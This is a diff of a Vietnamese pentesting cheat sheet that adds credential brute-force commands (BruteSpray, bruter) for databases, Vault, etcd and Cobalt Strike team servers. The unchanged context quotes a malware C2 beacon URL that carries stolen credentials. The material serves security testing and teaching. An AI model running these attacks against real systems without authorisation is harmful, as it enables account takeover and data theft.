@@ -105,6 +105,19 @@ Các hành vi sau đây được ghi nhận trong quy trình quét của phần 
 - **Đưa các kết quả tìm được ra ngoài** qua các beacon HTTP GET nhỏ, chẳng hạn `http://<c2>:9090/pst?i=<ip>&c=<svc_code>&u=<user>&p=<pass>&e=<extra>` (mã dịch vụ như `1=PMA`, `2=MySQL`, `3=FTP`, `4=Postgres`), đồng thời dùng lại User-Agent phổ biến của trình duyệt để hòa lẫn vào lưu lượng thông thường.
 - **Phun mật khẩu vào phpMyAdmin** có thể dò khoảng 80 đường dẫn có khả năng tồn tại bằng `GET /index.php?lang=en`, phát hiện các dấu hiệu PMA (`pmahomme`/`phpmyadmin.css`/`navigation.php`) và phân tích `codemirror.css?v=X.Y.Z` để chọn cách xác thực: phiên bản `<4.9` chấp nhận các tham số GET `pma_username`/`pma_password`; phiên bản `>=4.9` dùng POST với `server=1`, CSRF `token` và cùng thông tin đăng nhập đó.
 
+## <span class="translation-source-anchor" id="brute-force-from-scan-files"></span>Tấn công vét cạn từ tệp quét
+
+Để kiểm tra mọi dịch vụ được phát hiện qua quét cổng thay vì chạy một công cụ cho từng dịch vụ, [BruteSpray](https://github.com/x90skysn3k/brutespray) và [bruter](https://github.com/vflame6/bruter) đọc kết quả Nmap (GNMAP/XML), Nessus, và Nexpose rồi chọn mô-đun cho từng dịch vụ được phát hiện.<sup>[[18]](#references)[[19]](#references)</sup>
+
+```bash
+nmap -sV -oA scan 10.0.0.0/24 # writes scan.nmap, scan.gnmap and scan.xml
+
+brutespray -f scan.gnmap -u admin -p passwords.txt
+
+# Unauthenticated-access checks and vendor default credentials, then the built-in default wordlists
+bruter all -n scan.xml --defaults --vulns
+```
+
 ## <span class="translation-source-anchor" id="services"></span>Dịch vụ
 
 Sắp xếp theo thứ tự bảng chữ cái của tên dịch vụ.
@@ -146,7 +159,15 @@ legba scylla --username cassandra --password wordlists/passwords.txt --target lo
 [công cụ tấn công vét cạn](https://github.com/vflame6/bruter)
 
 ```bash
-bruter clickhouse -u default -p passwords.txt localhost:9000
+bruter clickhouse -t localhost:9000 -u default -p passwords.txt
+```
+
+### <span class="translation-source-anchor" id="cobalt-strike-team-server"></span>Máy chủ nhóm Cobalt Strike
+
+Người vận hành kết nối với máy chủ nhóm bằng một mật khẩu dùng chung, vì vậy không có tên người dùng nào để đoán: chỉ có mật khẩu được thử.<sup>[[19]](#references)[[20]](#references)</sup>
+
+```bash
+bruter cobaltstrike -t <IP>:50050 -p passwords.txt
 ```
 
 ### CouchDB
@@ -156,7 +177,7 @@ msf> use auxiliary/scanner/couchdb/couchdb_login
 hydra -L /usr/share/brutex/wordlists/simple-users.txt -P /usr/share/brutex/wordlists/password.lst localhost -s 5984 http-get /
 ```
 
-### Docker Registry
+### <span class="translation-source-anchor" id="docker-registry"></span>Kho lưu trữ Docker
 
 ```
 hydra -L /usr/share/brutex/wordlists/simple-users.txt  -P /usr/share/brutex/wordlists/password.lst 10.10.10.10 -s 5000 https-get /v2/
@@ -166,6 +187,12 @@ hydra -L /usr/share/brutex/wordlists/simple-users.txt  -P /usr/share/brutex/word
 
 ```
 hydra -L /usr/share/brutex/wordlists/simple-users.txt -P /usr/share/brutex/wordlists/password.lst localhost -s 9200 http-get /
+```
+
+### etcd
+
+```bash
+bruter etcd -t <IP>:2379 -u root -p passwords.txt
 ```
 
 ### FTP
@@ -220,6 +247,15 @@ hydra -l USERNAME -P /path/to/passwords.txt -f <IP> imap -V
 hydra -S -v -l USERNAME -P /path/to/passwords.txt -s 993 -f <IP> imap -V
 nmap -sV --script imap-brute -p <PORT> <IP>
 legba imap --username user --password data/passwords.txt --target localhost:993
+```
+
+### InfluxDB
+
+Để truy cập không cần xác thực và API 2.x dựa trên mã thông báo, hãy xem [Kiểm thử xâm nhập InfluxDB (8086/TCP)](../network-services-pentesting/8086-pentesting-influxdb.md).
+
+```bash
+# InfluxDB 1.x HTTP API (Basic authentication)
+bruter influxdb -t <IP>:8086 -u admin -p passwords.txt
 ```
 
 ### IRC
@@ -317,6 +353,14 @@ medusa -h <IP/Host> -u <username> -P <password_list> <-f | to stop medusa on fir
 
 #Legba
 legba mysql --username root --password wordlists/passwords.txt --target localhost:3306
+```
+
+### Neo4j
+
+Theo mặc định, Neo4j khóa tài khoản trong 5 giây sau 3 lần đăng nhập thất bại. Tài khoản bị khóa sẽ bị từ chối truy cập ngay cả khi nhập đúng mật khẩu, vì vậy việc thử đoán không giới hạn tốc độ có thể bỏ lỡ mật khẩu hợp lệ.<sup>[[21]](#references)</sup>
+
+```bash
+bruter neo4j -t <IP>:7687 -u neo4j -p passwords.txt
 ```
 
 ### OracleSQL
@@ -474,7 +518,7 @@ legba smb --target share.company.com --username admin --password data/passwords.
 ### SMPP
 
 ```bash
-bruter smpp -u smppclient1 -p passwords.txt localhost:2775
+bruter smpp -t localhost:2775 -u smppclient1 -p passwords.txt
 ```
 
 ### SMTP
@@ -544,6 +588,15 @@ legba telnet \
     --telnet-pass-prompt "Password: " \
     --telnet-prompt ":~$ " \
     --single-match # this option will stop the program when the first valid pair of credentials will be found, can be used with any plugin
+```
+
+### Vault (HashiCorp)
+
+Tính năng khóa người dùng của Vault được bật theo mặc định cho các phương thức xác thực `userpass`, `ldap` và `approle`: 5 lần đăng nhập thất bại sẽ khóa người dùng trong 15 phút, và người dùng bị khóa không thể đăng nhập cho đến khi hết thời gian khóa.<sup>[[22]](#references)</sup>
+
+```bash
+# userpass auth method at its default mount
+bruter vault -t <IP>:8200 -u users.txt -p passwords.txt
 ```
 
 ### VNC
@@ -1040,4 +1093,9 @@ Bẻ khóa hàm băm ứng dụng phổ biến
 - [15] [Chính sách đích đến LLM của hate_crack](https://github.com/trustedsec/hate_crack/blob/main/hate_crack/llm.py)
 - [16] [Cách sử dụng bkcrack](https://github.com/kimci86/bkcrack/blob/master/readme.md)
 - [17] [Hướng dẫn bkcrack với bản rõ đã biết](https://github.com/kimci86/bkcrack/blob/master/example/tutorial.md)
+- [18] [Kho lưu trữ BruteSpray và cách sử dụng](https://github.com/x90skysn3k/brutespray)
+- [19] [Kho lưu trữ bruter và cách sử dụng](https://github.com/vflame6/bruter)
+- [20] [Hướng dẫn sử dụng Cobalt Strike: Khởi động Team Server](https://hstechdocs.helpsystems.com/manuals/cobaltstrike/current/userguide/content/topics/welcome_starting-cs-team-server.htm)
+- [21] [Các thiết lập cấu hình Neo4j: `dbms.security.auth_max_failed_attempts` và `dbms.security.auth_lock_time`](https://neo4j.com/docs/operations-manual/current/configuration/configuration-settings/#config_dbms.security.auth_max_failed_attempts)
+- [22] [Khóa tài khoản người dùng Vault](https://developer.hashicorp.com/vault/docs/concepts/user-lockout)
 {{#include ../banners/hacktricks-training.md}}
